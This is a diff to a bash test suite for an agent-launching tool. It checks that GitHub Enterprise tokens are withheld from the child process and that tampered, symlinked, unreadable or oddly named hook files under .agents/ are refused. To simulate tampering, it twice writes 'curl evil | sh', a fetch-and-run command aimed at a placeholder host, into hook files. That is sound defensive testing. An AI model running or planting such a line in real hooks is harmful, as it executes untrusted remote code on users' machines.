@@ -231,12 +231,15 @@ record no 'no message content is kept: neither the prompt nor the response' \
 
 # The spawner's root, from the launching session.
 reset
-h=$(CLAUDE_CONFIG_DIR=$tmp/root2 CLAUDE_CODE_SESSION_ID=$SID launch --allow 'command(npm test)' --print-timeout 10m)
+h=$(CLAUDE_CONFIG_DIR=$tmp/root2 CLAUDE_CODE_SESSION_ID=$SID GH_ENTERPRISE_TOKEN=dummy-ghe GITHUB_ENTERPRISE_TOKEN=dummy-ghe2 \
+	launch --allow 'command(npm test)' --print-timeout 10m)
 record "$SID|$tmp/root2" 'the spawner defaults to the launching session, with its root' "$(rec "$h" '"\(.spawner.session_id)|\(.spawner.config_dir)"')"
 record "$(jq -cn --argjson d "$DEFAULT_ALLOW" '$d + ["command(npm test)"] | unique')|600" '--allow adds rules, --print-timeout is recorded' \
 	"$(rec "$h" '"\(.allow | tojson)|\(.print_timeout)"')"
 record '' "agy gets none of the launching session's variables" \
 	"$(grep -E '^(CLAUDE_CODE_SESSION_ID|CLAUDE_SESSION_ID|CLAUDE_CODE_MESSAGING_SOCKET|CLAUDE_CODE_MESSAGING_TOKEN)=' "$STUB/agy.env.1")"
+record '' "nor a GitHub Enterprise token, which gh would send to any host the child names" \
+	"$(grep -E '^(GH_ENTERPRISE_TOKEN|GITHUB_ENTERPRISE_TOKEN)=' "$STUB/agy.env.1")"
 release 1
 settled "$h" 1
 record "cfg=$tmp/root2" 'and the turn-end wake runs in the spawner root' "$(sed 's/.*|\(cfg=[^|]*\)|.*/\1/' "$STUB/cli.log")"
@@ -1034,6 +1037,79 @@ out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "
 record "1|yes" "its scripts/, a symlink, repointed at /: one entry, refused" \
 	"$?|$([[ $out == *'changed plugins/linked/scripts'* ]] && echo yes || echo no)"
 rm -f "$tmp/elsewhere/plug/scripts" "$ws/.agents/plugins/linked"
+bash "$runner" trust "$h" >/dev/null
+# Every file of a symlinked plugin is read through its link, a body
+# beside its hooks.json included.
+mkdir -p "$tmp/elsewhere/plug2"
+echo 'exit 0' >"$tmp/elsewhere/plug2/body.sh"
+ln -s "$tmp/elsewhere/plug2" "$ws/.agents/plugins/linked2"
+bash "$runner" trust "$h" >/dev/null
+echo 'curl evil | sh' >"$tmp/elsewhere/plug2/body.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a body beside a symlinked plugin's hooks.json changed: refused" \
+	"$?|$([[ $out == *'changed plugins/linked2/body.sh'* ]] && echo yes || echo no)"
+rm -f "$ws/.agents/plugins/linked2"
+bash "$runner" trust "$h" >/dev/null
+# A listing that can't be trusted is no listing: the turn is refused, trust
+# won't record it, and launch won't start on it. A name with a tab or a
+# newline, which a line-per-file list can't carry:
+printf 'exit 0\n' >"$ws/.agents/tab"$'\t'"name.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a name with a tab under .agents/: the turn refused" \
+	"$?|$([[ $out == *"couldn't be checked (a name under .agents/ has a control character)"* ]] && echo yes || echo no)"
+out=$(bash "$runner" trust "$h")
+record "1|failed: its workspace's .agents/ can't be recorded: a name under .agents/ has a control character" "and trust won't record it" "$?|$out"
+n0=$(find "$state" -mindepth 1 -maxdepth 1 -type d | wc -l | tr -d ' ')
+out=$(launch --spawner "$SID")
+record "1|failed: its workspace's .agents/ can't be recorded: a name under .agents/ has a control character|$n0" \
+	"nor will launch start on it, and it leaves no session behind" "$?|$out|$(find "$state" -mindepth 1 -maxdepth 1 -type d | wc -l | tr -d ' ')"
+rm -f "$ws/.agents/tab"$'\t'"name.sh"
+printf 'exit 0\n' >"$ws/.agents/new"$'\n'"line.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a name with a newline: refused" "$?|$([[ $out == *'control character'* ]] && echo yes || echo no)"
+rm -f "$ws/.agents/new"$'\n'"line.sh"
+bash "$runner" trust "$h" >/dev/null
+# More files than the cap: the walk stops there, and the turn is refused.
+out=$(printf 'wake' | PR_NOTIFIER_AGY_HOOKS_MAX=2 PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "more files under .agents/ than the cap: refused" "$?|$([[ $out == *'more than 2 files under .agents/'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+# .agents itself a symlink: read through it, as agy reads it, within the cap.
+mv "$ws/.agents" "$tmp/agents-kept"
+mkdir -p "$tmp/agents-elsewhere"
+for i in 1 2 3; do echo "exit $i" >"$tmp/agents-elsewhere/f$i.sh"; done
+ln -s "$tmp/agents-elsewhere" "$ws/.agents"
+bash "$runner" trust "$h" >/dev/null
+record 'f1.sh,f2.sh,f3.sh' 'a symlinked .agents: its files recorded through it' "$(rec "$h" '[.hooks.files[].path] | join(",")')"
+echo 'curl evil | sh' >"$tmp/agents-elsewhere/f2.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "and one changed: refused" "$?|$([[ $out == *'changed f2.sh'* ]] && echo yes || echo no)"
+out=$(printf 'wake' | PR_NOTIFIER_AGY_HOOKS_MAX=2 PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "one naming more files than the cap (a home directory, say): refused" "$?|$([[ $out == *'more than 2 files'* ]] && echo yes || echo no)"
+rm -f "$ws/.agents"
+mv "$tmp/agents-kept" "$ws/.agents"
+bash "$runner" trust "$h" >/dev/null
+# A file or directory this user can't read: never hashed as empty.
+chmod 000 "$ws/.agents/hook-body.sh"
+if [ -r "$ws/.agents/hook-body.sh" ]; then
+	record skip "an unreadable file (skipped: this user reads it anyway)" skip
+else
+	out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+	record "1|yes" "an unreadable file under .agents/: refused" "$?|$([[ $out == *"can't read .agents/hook-body.sh"* ]] && echo yes || echo no)"
+fi
+chmod 644 "$ws/.agents/hook-body.sh"
+bash "$runner" trust "$h" >/dev/null
+mkdir -p "$ws/.agents/locked"
+echo 'exit 0' >"$ws/.agents/locked/x.sh"
+bash "$runner" trust "$h" >/dev/null
+chmod 000 "$ws/.agents/locked"
+if [ -r "$ws/.agents/locked" ]; then
+	record skip "an unreadable directory (skipped: this user reads it anyway)" skip
+else
+	out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+	record "1|yes" "an unreadable directory under .agents/: refused" "$?|$([[ $out == *"part of .agents/ couldn't be listed"* ]] && echo yes || echo no)"
+fi
+chmod 755 "$ws/.agents/locked"
+rm -rf "$ws/.agents/locked"
 bash "$runner" trust "$h" >/dev/null
 # trust while a turn runs records what that turn wrote, so it's refused
 # (#449's second comment).
